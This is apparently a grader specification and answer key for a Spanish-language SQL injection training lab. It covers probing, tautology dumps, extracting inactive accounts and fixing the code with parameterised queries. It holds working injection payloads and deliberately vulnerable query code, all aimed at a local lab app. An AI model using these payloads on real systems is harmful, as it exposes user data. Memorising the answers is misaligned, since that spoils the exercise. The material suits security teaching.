@@ -1,0 +1,180 @@
+{
+ "lab": "inyeccion-sql-directorio",
+ "tools": [
+  "curl",
+  "python3",
+  "sqlite3",
+  "directorio-nivel",
+  "awk"
+ ],
+ "initial": [
+  {
+   "cmd": "curl -s -o /dev/null -w '%{http_code}' http://127.0.0.1:8000/",
+   "equals": "200"
+  },
+  {
+   "cmd": "directorio-nivel",
+   "equals": "Nivel de seguridad: bajo"
+  },
+  {
+   "cmd": "ls /root/informe | wc -l",
+   "equals": "0"
+  },
+  {
+   "cmd": "sqlite3 /opt/lab/directorio/directorio.db 'select count(*) from usuarios where activo = 0'",
+   "equals": "3"
+  },
+  {
+   "cmd": "curl -s -G http://127.0.0.1:8000/usuario --data-urlencode \"id='''\"",
+   "match": "^Error de la base de datos: unrecognized token"
+  },
+  {
+   "cmd": "curl -s -G http://127.0.0.1:8000/usuario --data-urlencode \"id=' OR '1'='1\" | grep -c '^Nombre:'",
+   "equals": "11"
+  }
+ ],
+ "negative": [
+  {
+   "label": "sin provocar el error",
+   "check": "sonda",
+   "cmds": [
+    "curl -s -G http://127.0.0.1:8000/usuario --data-urlencode \"id=1\""
+   ],
+   "message": "Aún no has provocado"
+  },
+  {
+   "label": "error provocado solo con el nivel imposible",
+   "check": "sonda",
+   "cmds": [
+    "directorio-nivel imposible",
+    "curl -s -G http://127.0.0.1:8000/usuario --data-urlencode \"id='''\""
+   ],
+   "message": "Aún no has provocado"
+  },
+  {
+   "label": "consulta mal reconstruida",
+   "check": "sonda",
+   "cmds": [
+    "curl -s -G http://127.0.0.1:8000/usuario --data-urlencode \"id='''\"",
+    "printf '%s\\n' \"SELECT nombre, apellido FROM usuarios WHERE id = ''';\" > /root/informe/consulta.txt"
+   ],
+   "message": "no es la que construyó"
+  },
+  {
+   "label": "tautología sin comparar con el nivel imposible",
+   "check": "tautologia",
+   "cmds": [
+    "curl -s -G http://127.0.0.1:8000/usuario --data-urlencode \"id=' OR '1'='1\""
+   ],
+   "message": "repite la misma entrada"
+  },
+  {
+   "label": "tautología: consulta sin la comilla de cierre del valor",
+   "check": "tautologia",
+   "cmds": [
+    "curl -s -G http://127.0.0.1:8000/usuario --data-urlencode \"id=' OR '1'='1\"",
+    "directorio-nivel imposible",
+    "curl -s -G http://127.0.0.1:8000/usuario --data-urlencode \"id=' OR '1'='1\"",
+    "directorio-nivel bajo",
+    "printf '%s\\n' \"SELECT nombre, apellido FROM usuarios WHERE id = ' OR '1'='1';\" > /root/informe/tautologia.txt"
+   ],
+   "message": "no es la que construyó"
+  },
+  {
+   "label": "búsqueda legítima sin inyección",
+   "check": "cuentas-ocultas",
+   "cmds": [
+    "curl -s -G http://127.0.0.1:8000/buscar --data-urlencode \"apellido=Garc\""
+   ],
+   "message": "Ninguna búsqueda"
+  },
+  {
+   "label": "lista incompleta de cuentas",
+   "check": "cuentas-ocultas",
+   "cmds": [
+    "curl -s -G http://127.0.0.1:8000/buscar --data-urlencode \"apellido=%' AND activo = 0 -- \" | awk '/^Usuario:/{print $2}' | head -2 > /root/informe/inactivas.txt"
+   ],
+   "message": "Faltan 1"
+  },
+  {
+   "label": "lista con una cuenta activa",
+   "check": "cuentas-ocultas",
+   "cmds": [
+    "curl -s -G http://127.0.0.1:8000/buscar --data-urlencode \"apellido=%' AND activo = 0 -- \" | awk '/^Usuario:/{print $2}' > /root/informe/inactivas.txt",
+    "echo jmartin >> /root/informe/inactivas.txt"
+   ],
+   "message": "no están dados de baja"
+  },
+  {
+   "label": "código sin corregir",
+   "check": "corregir",
+   "cmds": [],
+   "message": "error de la base de datos"
+  },
+  {
+   "label": "copiar imposible.py (pierde la búsqueda por apellido)",
+   "check": "corregir",
+   "cmds": [
+    "cp /opt/lab/directorio/imposible.py /opt/lab/directorio/consultas.py"
+   ],
+   "message": "buscar_por_apellido"
+  },
+  {
+   "label": "solo corregida la búsqueda por id",
+   "check": "corregir",
+   "cmds": [
+    "printf '%s\\n' 'def buscar_por_id(conexion, id_):' '    consulta = \"SELECT nombre, apellido FROM usuarios WHERE id = ?;\"' '    return conexion.execute(consulta, (id_,)).fetchall()' '' 'def buscar_por_apellido(conexion, texto):' '    consulta = f\"SELECT usuario, nombre, apellido, departamento FROM usuarios WHERE apellido LIKE {chr(39)}%{texto}%{chr(39)} AND activo = 1;\"' '    return conexion.execute(consulta).fetchall()' > /opt/lab/directorio/consultas.py"
+   ],
+   "message": "buscar_por_apellido"
+  },
+  {
+   "label": "quitar las comillas rompe O'Connor",
+   "check": "corregir",
+   "cmds": [
+    "printf '%s\\n' 'def buscar_por_id(conexion, id_):' '    consulta = \"SELECT nombre, apellido FROM usuarios WHERE id = ?;\"' '    return conexion.execute(consulta, (id_,)).fetchall()' '' 'def buscar_por_apellido(conexion, texto):' '    texto = texto.replace(chr(39), \"\")' '    consulta = \"SELECT usuario, nombre, apellido, departamento FROM usuarios WHERE apellido LIKE \" + chr(39) + \"%\" + texto + \"%\" + chr(39) + \" AND activo = 1;\"' '    return conexion.execute(consulta).fetchall()' > /opt/lab/directorio/consultas.py"
+   ],
+   "message": "debería devolver \\['soconnor'\\]"
+  },
+  {
+   "label": "escapar comillas a mano",
+   "check": "corregir",
+   "cmds": [
+    "printf '%s\\n' 'def buscar_por_id(conexion, id_):' '    consulta = \"SELECT nombre, apellido FROM usuarios WHERE id = ?;\"' '    return conexion.execute(consulta, (id_,)).fetchall()' '' 'def buscar_por_apellido(conexion, texto):' '    texto = texto.replace(chr(39), chr(39) * 2)' '    consulta = \"SELECT usuario, nombre, apellido, departamento FROM usuarios WHERE apellido LIKE \" + chr(39) + \"%\" + texto + \"%\" + chr(39) + \" AND activo = 1;\"' '    return conexion.execute(consulta).fetchall()' > /opt/lab/directorio/consultas.py"
+   ],
+   "message": "parametrizadas"
+  }
+ ],
+ "solution": [
+  {
+   "activity": "sonda",
+   "cmds": [
+    "curl -s -G http://127.0.0.1:8000/usuario --data-urlencode \"id='''\"",
+    "printf '%s\\n' \"SELECT nombre, apellido FROM usuarios WHERE id = ''''';\" > /root/informe/consulta.txt"
+   ]
+  },
+  {
+   "activity": "tautologia",
+   "cmds": [
+    "curl -s -G http://127.0.0.1:8000/usuario --data-urlencode \"id=' OR '1'='1\"",
+    "directorio-nivel imposible",
+    "curl -s -G http://127.0.0.1:8000/usuario --data-urlencode \"id=' OR '1'='1\"",
+    "directorio-nivel bajo",
+    "printf '%s\\n' \"SELECT nombre, apellido FROM usuarios WHERE id = '' OR '1'='1';\" > /root/informe/tautologia.txt"
+   ]
+  },
+  {
+   "activity": "cuentas-ocultas",
+   "cmds": [
+    "curl -s -G http://127.0.0.1:8000/buscar --data-urlencode \"apellido=%' AND activo = 0 -- \" | awk '/^Usuario:/{print $2}' > /root/informe/inactivas.txt"
+   ]
+  },
+  {
+   "activity": "corregir",
+   "cmds": [
+    "printf '%s\\n' 'def buscar_por_id(conexion, id_):' '    consulta = \"SELECT nombre, apellido FROM usuarios WHERE id = ?;\"' '    return conexion.execute(consulta, (id_,)).fetchall()' '' 'def buscar_por_apellido(conexion, texto):' '    consulta = (\"SELECT usuario, nombre, apellido, departamento FROM usuarios \"' '                \"WHERE apellido LIKE ? AND activo = 1 ORDER BY apellido;\")' '    return conexion.execute(consulta, (\"%\" + texto + \"%\",)).fetchall()' > /opt/lab/directorio/consultas.py",
+    "curl -s -G http://127.0.0.1:8000/usuario --data-urlencode \"id=' OR '1'='1\"",
+    "curl -s -G http://127.0.0.1:8000/buscar --data-urlencode \"apellido=O'Co\""
+   ]
+  }
+ ]
+}
